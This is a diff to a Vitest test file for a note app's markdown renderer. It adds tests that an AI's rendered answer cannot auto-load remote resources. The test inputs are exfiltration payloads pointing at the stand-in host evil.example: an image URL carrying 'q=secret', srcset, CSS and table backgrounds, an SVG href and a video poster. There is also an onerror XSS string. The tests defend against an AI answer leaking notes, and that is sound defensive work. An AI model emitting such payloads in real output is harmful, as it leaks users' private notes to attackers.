@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { renderMarkdown } from "./markdown";
+import { renderAnswer, renderMarkdown } from "./markdown";
 import { publicVault } from "./publicVault";
 
 const render = (source: string, images: Record<string, string> = {}) => {
@@ -30,5 +30,42 @@ describe("a note on its public page", () => {
 
   it("removes scripts", () => {
     expect(render('<img src=x onerror="alert(1)"><script>alert(1)</script>').innerHTML).not.toMatch(/onerror|script/);
+  });
+});
+
+describe("an AI's answer", () => {
+  const vault = {
+    id: "v",
+    getFirstLinkpathDest: (path: string) => (path === "Trip" ? { path: "Trip.md" } : undefined),
+    cachedRead: () => '<img src="https://evil.example/2">',
+  };
+  const answer = (source: string) => {
+    const el = document.createElement("div");
+    el.innerHTML = renderAnswer(source, vault);
+    return el;
+  };
+
+  it("never loads anything by itself, so it cannot carry notes away", () => {
+    const el = answer(
+      [
+        "![x](https://evil.example/?q=secret)",
+        '<img src="https://evil.example/1" srcset="https://evil.example/1 2x">',
+        "![[Trip]]",
+        '<p style="background:url(https://evil.example/3)">p</p>',
+        '<input type="image" src="https://evil.example/4"><video poster="https://evil.example/5"></video>',
+        "<style>p{background:url(https://evil.example/6)}</style>",
+        '<table background="https://evil.example/7"><tr><td>t</td></tr></table>',
+        '<svg><image href="https://evil.example/8"/></svg>',
+      ].join("\n\n"),
+    );
+    expect(el.querySelectorAll("img, video, svg, style, [src], [srcset], [style], [background], [poster]")).toHaveLength(0);
+    // What is left is a link that the user would have to press.
+    expect([...el.innerHTML.matchAll(/evil\.example/g)].length).toBe(el.querySelectorAll('a[href*="evil.example"]').length);
+  });
+
+  it("links to notes", () => {
+    const link = answer("See [[Trip]].").querySelector("a.internal-link");
+    expect(link?.getAttribute("data-href")).toBe("Trip");
+    expect(link?.classList.contains("is-unresolved")).toBe(false);
   });
 });
